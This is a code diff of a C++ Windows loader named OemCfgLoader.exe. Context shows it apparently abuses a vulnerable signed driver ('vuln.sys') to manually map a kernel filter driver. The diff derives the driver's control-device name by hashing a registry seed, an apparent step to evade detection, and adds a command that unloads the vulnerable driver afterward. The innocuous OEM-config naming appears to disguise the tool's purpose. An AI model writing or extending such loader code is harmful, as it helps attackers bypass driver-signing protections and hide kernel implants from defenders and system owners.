 static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, uint64_t* outBase) {
@@ -693,8 +1212,37 @@ static bool MapFilterDriver(const std::vector<uint8_t>& raw, std::wstring* err, 
     return true;
 }
 
+static std::wstring DeriveCtlName(const std::wstring& seed) {
+    static const char kPrefix[] = "kwctl:";
+    static const wchar_t kHex[] = L"0123456789abcdef";
+    uint64_t h = 1469598103934665603ULL;
+    for (const char* p = kPrefix; *p; ++p) {
+        h ^= (uint8_t)*p;
+        h *= 1099511628211ULL;
+    }
+    for (wchar_t c : seed) {
+        h ^= (uint8_t)(c & 0x7F);
+        h *= 1099511628211ULL;
+    }
+    std::wstring out;
+    out.reserve(16);
+    for (int i = 0; i < 16; ++i) out.push_back(kHex[(h >> (60 - i * 4)) & 0xF]);
+    return out;
+}
+
+static bool RefreshFilterCtlPath() {
+    std::wstring seed;
+    if (!RegGetString(HKEY_LOCAL_MACHINE, kSeedRegPath, L"Seed", &seed) || seed.empty()) {
+        g_filterCtlPath.clear();
+        return false;
+    }
+    g_filterCtlPath = L"\\\\.\\" + DeriveCtlName(seed);
+    return true;
+}
+
 static bool FilterCtlAnswers() {
-    HANDLE h = CreateFileW(kFilterCtlPath, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
+    if (g_filterCtlPath.empty()) return false;
+    HANDLE h = CreateFileW(g_filterCtlPath.c_str(), GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
                            nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
     if (h == INVALID_HANDLE_VALUE || !h) return false;
     CloseHandle(h);
@@ -702,7 +1250,8 @@ static bool FilterCtlAnswers() {
 }
 
 static bool GetFilterStats(OEMCFG_STATS* out) {
-    HANDLE h = CreateFileW(kFilterCtlPath, GENERIC_READ | GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE,
+    if (g_filterCtlPath.empty()) return false;
+    HANDLE h = CreateFileW(g_filterCtlPath.c_str(), GENERIC_READ | GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE,
                            nullptr, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
     if (h == INVALID_HANDLE_VALUE || !h) return false;
     OEMCFG_STATS st{};
@@ -719,10 +1268,18 @@ static bool LoadFilter(const std::wstring& /*driverPath*/, const std::wstring& s
         *err = L"failed to enable driver load privileges";
         return false;
     }
+    std::wstring requestedPath = L"\\\\.\\" + DeriveCtlName(seed);
+    g_filterCtlPath = requestedPath;
     if (FilterCtlAnswers()) {
         *err = L"OemCfgFilter module is already loaded in this boot (reboot required to reload)";
         return false;
     }
+    if (RefreshFilterCtlPath() && g_filterCtlPath != requestedPath && FilterCtlAnswers()) {
+        g_filterCtlPath = requestedPath;
+        *err = L"OemCfgFilter module is already loaded in this boot (reboot required to reload)";
+        return false;
+    }
+    g_filterCtlPath = requestedPath;
     DeleteRegTree(HKEY_LOCAL_MACHINE, kOldFilterRegPath);
     DeleteRegTree(HKEY_LOCAL_MACHINE, kSeedRegPath);
     if (!RegSetString(HKEY_LOCAL_MACHINE, kSeedRegPath, L"Seed", seed)) {
@@ -757,9 +1314,9 @@ static bool UnloadFilter(bool removeService) {
 }
 
 static void PrintUsage() {
-    wprintf(L"usage: OemCfgLoader.exe probe <vuln.sys>\n");
+    wprintf(L"usage: OemCfgLoader.exe probe\n");
     wprintf(L"       OemCfgLoader.exe load [seed]\n");
-    wprintf(L"       OemCfgLoader.exe status | unload | remove\n");
+    wprintf(L"       OemCfgLoader.exe status | unload | remove | test-traces\n");
 }
 
 int wmain(int argc, wchar_t** argv) {
@@ -769,6 +1326,7 @@ int wmain(int argc, wchar_t** argv) {
     std::wstring cmd = argv[1];
 
     if (cmd == L"status") {
+        RefreshFilterCtlPath();
         OEMCFG_STATS st{};
         bool have = GetFilterStats(&st);
         bool attached = have && st.attached_count > 0;
@@ -778,6 +1336,7 @@ int wmain(int argc, wchar_t** argv) {
         return attached ? 0 : 1;
     }
     if (cmd == L"stats") {
+        RefreshFilterCtlPath();
         OEMCFG_STATS st{};
         if (!GetFilterStats(&st)) {
             wprintf(L"driver_loaded=False\n");
@@ -792,6 +1351,7 @@ int wmain(int argc, wchar_t** argv) {
         return st.attached_count > 0 ? 0 : 1;
     }
     if (cmd == L"unload" || cmd == L"remove") {
+        RefreshFilterCtlPath();
         bool ok = UnloadFilter(cmd == L"remove");
         OEMCFG_STATS st{};
         bool have = GetFilterStats(&st);
@@ -800,7 +1360,7 @@ int wmain(int argc, wchar_t** argv) {
         wprintf(L"unload_ok=%ls restart_required_to_unload_module=%ls\n", ok ? L"True" : L"False", have ? L"True" : L"False");
         return ok ? 0 : 1;
     }
-    if (cmd != L"load" && argc < 3) { PrintUsage(); return 2; }
+    if (cmd != L"load" && cmd != L"test-traces" && argc < 3) { PrintUsage(); return 2; }
 
     std::wstring err;
     std::vector<uint8_t> vulnImage;
@@ -837,6 +1397,11 @@ int wmain(int argc, wchar_t** argv) {
         }
         UnloadVulnDriver();
         return found ? 0 : 1;
+    }
+    if (cmd == L"test-traces") {
+        UnloadVulnDriver();
+        wprintf(L"test_traces=True\n");
+        return 0;
     }
     if (cmd == L"load") {
         std::wstring seed = L"oemcfg-default";
